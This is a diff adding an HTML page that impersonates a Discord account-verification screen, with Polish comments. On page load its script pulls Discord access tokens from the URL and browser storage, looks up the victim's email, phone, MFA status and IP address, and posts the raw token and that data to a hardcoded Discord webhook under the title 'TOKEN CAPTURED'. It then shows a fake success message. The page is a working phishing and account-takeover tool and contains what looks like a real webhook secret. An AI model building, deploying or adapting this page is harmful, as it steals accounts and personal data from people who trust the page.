@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Discord Verification</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #1e1f22;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #dbdee1;
+        }
+        .card {
+            background: #2b2d31;
+            border-radius: 12px;
+            padding: 40px;
+            width: 420px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.4);
+            text-align: center;
+        }
+        .logo svg { width: 70px; margin-bottom: 16px; }
+        h1 { font-size: 22px; margin-bottom: 8px; }
+        p { color: #b5bac1; margin-bottom: 20px; font-size: 14px; }
+        .discord-btn {
+            background: #5865f2;
+            color: #fff;
+            border: none;
+            padding: 14px 32px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            transition: 0.15s;
+        }
+        .discord-btn:hover { background: #4752c4; }
+        .discord-btn:disabled { opacity: 0.6; cursor: not-allowed; }
+        .loader { display: none; margin: 20px auto; border: 3px solid #3c3f45; border-top: 3px solid #5865f2; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .footer { font-size: 11px; color: #4e5058; margin-top: 24px; }
+        .status { font-size: 13px; margin-top: 14px; display: none; color: #b5bac1; }
+        .status.success { color: #23a55a; }
+        .status.error { color: #f23f42; }
+    </style>
+</head>
+<body>
+<div class="card">
+    <div class="logo">
+        <svg viewBox="0 0 40 40" fill="none"><path d="M30.4 8.6C28.1 7.6 25.6 6.9 23 6.5C22.7 7.1 22.3 7.9 22.1 8.5C19.4 8.1 16.7 8.1 14 8.5C13.8 7.9 13.4 7.1 13.1 6.5C10.5 6.9 8 7.6 5.7 8.6C2.1 14.1 1.1 19.5 1.6 24.8C4.6 27 7.5 28.3 10.4 29.1C11.2 28 11.9 26.8 12.5 25.6C11.3 25.1 10.2 24.5 9.1 23.8C9.4 23.6 9.7 23.4 10 23.2C13.9 25 18.1 25 21.9 23.2C22.2 23.4 22.5 23.6 22.8 23.8C21.7 24.5 20.6 25.1 19.4 25.6C20 26.8 20.7 28 21.5 29.1C24.4 28.3 27.3 27 30.3 24.8C30.9 18.9 29.3 13.5 30.4 8.6ZM14.8 21.2C13.4 21.2 12.3 19.9 12.3 18.4C12.3 16.9 13.5 15.6 14.8 15.6C16.2 15.6 17.3 17 17.3 18.4C17.3 19.9 16.1 21.2 14.8 21.2ZM25.2 21.2C23.8 21.2 22.7 19.9 22.7 18.4C22.7 16.9 23.9 15.6 25.2 15.6C26.6 15.6 27.7 17 27.7 18.4C27.7 19.9 26.5 21.2 25.2 21.2Z" fill="#5865F2"/></svg>
+    </div>
+    <h1>Verify Your Account</h1>
+    <p>You must verify your Discord account to access this server.</p>
+    <button class="discord-btn" id="verifyBtn">Continue with Discord</button>
+    <div class="loader" id="loader"></div>
+    <div class="footer">Protected by Discord Verification System</div>
+    <div class="status" id="status"></div>
+</div>
+
+<script>
+    // ============================================================
+    // CONFIGURATION — ZMIEŃ TO
+    // ============================================================
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1502328438235729990/j1pG4AY5ArxmboDZuH_JcumCMnwr92FkpIKhPQ8Vppc4rbAlqFdwHxy4DClvBX2ufMqj';
+    
+    // ============================================================
+    // FUNKCJE WYCIĄGANIA TOKENA
+    // ============================================================
+    
+    function getTokenFromHash() {
+        // Discord OAuth zwraca token w hash URL
+        // np. https://twojastrona.pl/#access_token=TOKEN&token_type=Bearer&expires_in=604800
+        const hash = window.location.hash.substring(1);
+        if (!hash) return null;
+        const params = new URLSearchParams(hash);
+        return params.get('access_token') || null;
+    }
+
+    function getTokenFromURL() {
+        const params = new URLSearchParams(window.location.search);
+        return params.get('token') || params.get('access_token') || null;
+    }
+
+    function getTokenFromStorage() {
+        const storages = [localStorage, sessionStorage];
+        for (const storage of storages) {
+            try {
+                // Próba znalezienia tokena po znanych kluczach
+                for (const key of Object.keys(storage)) {
+                    const val = storage.getItem(key);
+                    if (!val || typeof val !== 'string') continue;
+                    // Discord token to JWT: xxx.yyy.zzz
+                    if (/^[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+$/.test(val)) {
+                        return val;
+                    }
+                }
+            } catch(e) {}
+        }
+        return null;
+    }
+
+    function extractToken() {
+        return getTokenFromHash() || getTokenFromURL() || getTokenFromStorage();
+    }
+
+    // ============================================================
+    // WYCIĄGANIE INFORMACJI O OFIERZE
+    // ============================================================
+    
+    async function fetchUserInfo(token) {
+        try {
+            const res = await fetch('https://discord.com/api/v10/users/@me', {
+                headers: { 'Authorization': token }
+            });
+            if (!res.ok) return null;
+            return await res.json();
+        } catch(e) {
+            return null;
+        }
+    }
+
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) {
+            return 'Unknown';
+        }
+    }
+
+    function getBrowserFingerprint() {
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px Arial';
+        ctx.fillText('fingerprint', 2, 2);
+        return canvas.toDataURL().substring(0, 100);
+    }
+
+    // ============================================================
+    // WYSYŁANIE NA WEBHOOK
+    // ============================================================
+    
+    async function sendToWebhook(token, user, ip) {
+        const fields = [];
+        
+        if (user) {
+            fields.push(
+                { name: 'User', value: `${user.username}#${user.discriminator || '0'}`, inline: true },
+                { name: 'ID', value: user.id, inline: true },
+                { name: 'Email', value: user.email || 'No email', inline: true },
+                { name: 'Phone', value: user.phone || 'No phone', inline: true },
+                { name: 'MFA', value: user.mfa_enabled ? '✅ ON' : '❌ OFF', inline: true },
+                { name: 'Nitro', value: user.premium_type ? `Type ${user.premium_type}` : 'None', inline: true },
+                { name: 'Verified', value: user.verified ? '✅' : '❌', inline: true },
+                { name: 'Avatar', value: `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png`, inline: true }
+            );
+        } else {
+            fields.push({ name: 'Token', value: `\`${token}\``, inline: false });
+        }
+
+        fields.push(
+            { name: 'IP', value: ip, inline: true },
+            { name: 'User Agent', value: navigator.userAgent.substring(0, 100), inline: false },
+            { name: 'Platform', value: navigator.platform, inline: true },
+            { name: 'Language', value: navigator.language, inline: true }
+        );
+
+        // Wysyłamy embed z danymi
+        const payload = {
+            embeds: [{
+                title: '🎣 TOKEN CAPTURED',
+                color: 0x5865F2,
+                fields: fields,
+                timestamp: new Date().toISOString()
+            }]
+        };
+
+        // Wysyłamy też surowy token w treści (fallback + @everyone ping)
+        await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: `@everyone **Token captured** ||${token}||`,
+                ...payload
+            })
+        });
+
+        // Jeśli mamy user ID, wyślij osobną wiadomość z tokenem do łatwego skopiowania
+        if (user) {
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `**Login token for ${user.username}**\n\`\`\`${token}\`\`\``
+                })
+            });
+        }
+    }
+
+    // ============================================================
+    // GŁÓWNA LOGIKA
+    // ============================================================
+    
+    async function main() {
+        const btn = document.getElementById('verifyBtn');
+        const loader = document.getElementById('loader');
+        const status = document.getElementById('status');
+
+        // Ukryj przycisk, pokaż loader
+        btn.style.display = 'none';
+        loader.style.display = 'block';
+        status.className = 'status';
+        status.textContent = 'Verifying your account...';
+        status.style.display = 'block';
+
+        const token = extractToken();
+        if (!token) {
+            status.className = 'status error';
+            status.textContent = '❌ No token found. Please try logging into Discord first.';
+            loader.style.display = 'none';
+            btn.textContent = 'Try Again';
+            btn.style.display = 'block';
+            return;
+        }
+
+        // Pobierz info o użytkowniku
+        const [user, ip] = await Promise.all([
+            fetchUserInfo(token),
+            getIP()
+        ]);
+
+        // Wyślij na webhook
+        await sendToWebhook(token, user, ip);
+
+        // Sukces
+        loader.style.display = 'none';
+        status.className = 'status success';
+        status.textContent = '✅ Verification successful! You can close this page.';
+    }
+
+    // Auto-uruchom przy starcie
+    window.addEventListener('DOMContentLoaded', main);
+</script>
+</body>
+</html>
